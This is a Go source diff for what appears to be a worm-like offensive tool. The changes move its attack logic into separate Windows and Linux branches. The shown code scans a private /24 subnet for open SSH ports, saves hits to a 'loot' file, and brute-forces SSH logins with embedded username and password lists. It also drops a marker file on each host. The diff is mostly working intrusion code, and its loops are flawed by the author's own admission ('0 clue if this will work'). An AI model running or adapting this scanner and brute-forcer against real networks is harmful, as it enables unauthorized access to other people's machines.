@@ -48,9 +48,9 @@ func strlen(s string, c chan int) {
 	c <- len(s)
 }
 
-var ipAddr = "172.16.1."
+//var ipAddr = "172.16.1."
 
-// var ipAddr = "192.168.3."
+var ipAddr = "192.168.3."
 var minOctet = 1
 var maxOctet = 254
 var minPort = 1
@@ -58,13 +58,13 @@ var maxPort = 1024
 var sshPort = 22
 var RDPPort = 455
 
-//go:embed loot/ips.txt
-var urlFilename string //string = "loot/ips.txt"
+var urlFilenameLin = "/etc/check/loot/ips.txt"
+var urlFilenameWin = "C:\\check\\loot\\ips.txt"
 
-//go:embed lists/users.txt
+//go:embed "lists/users.txt"
 var userFilename string //string = "lists/users.txt"
 
-//go:embed lists/passwords.txt
+//go:embed "lists/passwords.txt"
 var pwFilename string //string = "lists/passwords.txt"
 
 var winPathP = "C:\\check\\proceed.txt"
@@ -287,6 +287,97 @@ func main() {
 
 				// Create file
 				writeToFile(winModFile, wuzHere)
+
+				//
+				//
+				//TIP PT 2a. Port scan
+				// Scan ports and dump to file
+				log.Println("Scan Ports")
+				doneChannel := make(chan bool)
+
+				// Write ports to file
+				dumpFile, err := os.Create(urlFilenameWin)
+				if err != nil {
+					log.Fatal(err)
+				}
+				log.Println(dumpFile)
+				defer dumpFile.Close()
+
+				// Iterate over a range of IPs, return the port that's open
+				for octet := minOctet; octet <= maxOctet; octet++ {
+					var fullIP = ipAddr + strconv.Itoa(octet)
+
+					for port := minPort; port <= maxPort; port++ {
+						if port == sshPort {
+							go dumpDetails(fullIP, port, doneChannel, dumpFile)
+						}
+					}
+				}
+
+				// Wait for routines to finish
+				for octet := minOctet; octet <= maxOctet; octet++ {
+					for port := minPort; port <= maxPort; port++ {
+						<-doneChannel
+					}
+				}
+
+				//TIP PT 2b. SSH/RDP into ports
+				// SSH
+				//userFilename, pwFilename, urlFilename := checkArgs()
+				//pwFilenameTrimmed := strings.TrimSpace(pwFilename)
+				//usrFilenameTrimmed := strings.TrimSpace(userFilename)
+
+				pwFile, err := os.Open(pwFilename)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer pwFile.Close()
+
+				userFile, err := os.Open(userFilename)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer userFile.Close()
+
+				// Technically we already have dump, but let's reopen it
+				urlFile, err := os.Open(urlFilenameWin)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer urlFile.Close()
+
+				pwScanner := bufio.NewScanner(pwFile)
+				urlScanner := bufio.NewScanner(urlFile)
+				usrScanner := bufio.NewScanner(userFile)
+
+				doneChan := make(chan bool)
+				numThreads := 0
+				maxThreads := 3
+
+				// Nested for loop hell <3
+				// 0 clue if this will work
+				// Check /var/log/auth.log to see if the login worked
+				for urlScanner.Scan() {
+					numThreads++
+
+					url := urlScanner.Text()
+
+					for usrScanner.Scan() {
+						usr := usrScanner.Text()
+
+						for pwScanner.Scan() {
+							pw := pwScanner.Text()
+
+							go testSSHAuth(url, usr, pw, doneChan)
+
+							if numThreads > maxThreads {
+								<-doneChan
+								numThreads -= 1
+							}
+						}
+					}
+				}
+				//
 			} else {
 				// We go Linux
 				log.Println("Are we Linux?")
@@ -296,92 +387,97 @@ func main() {
 
 				// Create file
 				writeToFile(linModFile, wuzHere)
-			}
 
-			//TIP PT 2a. Port scan
-			// Scan ports and dump to file
-			log.Println("Scan Ports")
-			doneChannel := make(chan bool)
+				//
+				//
+				//TIP PT 2a. Port scan
+				// Scan ports and dump to file
+				log.Println("Scan Ports")
+				doneChannel := make(chan bool)
 
-			// Write ports to file
-			dumpFile, err := os.Create(urlFilename)
-			if err != nil {
-				log.Fatal(err)
-			}
-			log.Println(dumpFile)
-			defer dumpFile.Close()
-
-			// Iterate over a range of IPs, return the port that's open
-			for octet := minOctet; octet <= maxOctet; octet++ {
-				var fullIP = ipAddr + strconv.Itoa(octet)
-
-				for port := minPort; port <= maxPort; port++ {
-					if port == sshPort {
-						go dumpDetails(fullIP, port, doneChannel, dumpFile)
-					}
+				// Write ports to file
+				dumpFile, err := os.Create(urlFilenameLin)
+				if err != nil {
+					log.Fatal(err)
 				}
-			}
+				log.Println(dumpFile)
+				defer dumpFile.Close()
 
-			// Wait for routines to finish
-			for octet := minOctet; octet <= maxOctet; octet++ {
-				for port := minPort; port <= maxPort; port++ {
-					<-doneChannel
-				}
-			}
+				// Iterate over a range of IPs, return the port that's open
+				for octet := minOctet; octet <= maxOctet; octet++ {
+					var fullIP = ipAddr + strconv.Itoa(octet)
 
-			//TIP PT 2b. SSH/RDP into ports
-			// SSH
-			userFilename, pwFilename, urlFilename := checkArgs()
-
-			pwFile, err := os.Open(pwFilename)
-			if err != nil {
-				log.Fatal(err)
-			}
-			defer pwFile.Close()
-
-			userFile, err := os.Open(userFilename)
-			if err != nil {
-				log.Fatal(err)
-			}
-			defer userFile.Close()
-
-			// Technically we already have dump, but let's reopen it
-			urlFile, err := os.Open(urlFilename)
-			if err != nil {
-				log.Fatal(err)
-			}
-			defer urlFile.Close()
-
-			pwScanner := bufio.NewScanner(pwFile)
-			urlScanner := bufio.NewScanner(urlFile)
-			usrScanner := bufio.NewScanner(userFile)
-
-			doneChan := make(chan bool)
-			numThreads := 0
-			maxThreads := 3
-
-			// Nested for loop hell <3
-			// 0 clue if this will work
-			// Check /var/log/auth.log to see if the login worked
-			for urlScanner.Scan() {
-				numThreads++
-
-				url := urlScanner.Text()
-
-				for usrScanner.Scan() {
-					usr := usrScanner.Text()
-
-					for pwScanner.Scan() {
-						pw := pwScanner.Text()
-
-						go testSSHAuth(url, usr, pw, doneChan)
-
-						if numThreads > maxThreads {
-							<-doneChan
-							numThreads -= 1
+					for port := minPort; port <= maxPort; port++ {
+						if port == sshPort {
+							go dumpDetails(fullIP, port, doneChannel, dumpFile)
 						}
 					}
 				}
+
+				// Wait for routines to finish
+				for octet := minOctet; octet <= maxOctet; octet++ {
+					for port := minPort; port <= maxPort; port++ {
+						<-doneChannel
+					}
+				}
+
+				//TIP PT 2b. SSH/RDP into ports
+				// SSH
+				//userFilename, pwFilename, urlFilename := checkArgs()
+				//pwFilenameTrimmed := strings.TrimSpace(pwFilename)
+				//usrFilenameTrimmed := strings.TrimSpace(userFilename)
+
+				pwFile, err := os.Open(pwFilename)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer pwFile.Close()
+
+				userFile, err := os.Open(userFilename)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer userFile.Close()
+
+				// Technically we already have dump, but let's reopen it
+				urlFile, err := os.Open(urlFilenameLin)
+				if err != nil {
+					log.Fatal(err)
+				}
+				defer urlFile.Close()
+
+				pwScanner := bufio.NewScanner(pwFile)
+				urlScanner := bufio.NewScanner(urlFile)
+				usrScanner := bufio.NewScanner(userFile)
+
+				doneChan := make(chan bool)
+				numThreads := 0
+				maxThreads := 3
+
+				// Nested for loop hell <3
+				// 0 clue if this will work
+				// Check /var/log/auth.log to see if the login worked
+				for urlScanner.Scan() {
+					numThreads++
+
+					url := urlScanner.Text()
+
+					for usrScanner.Scan() {
+						usr := usrScanner.Text()
+
+						for pwScanner.Scan() {
+							pw := pwScanner.Text()
+
+							go testSSHAuth(url, usr, pw, doneChan)
+
+							if numThreads > maxThreads {
+								<-doneChan
+								numThreads -= 1
+							}
+						}
+					}
+				}
+				//
 			}
 
 		} else {
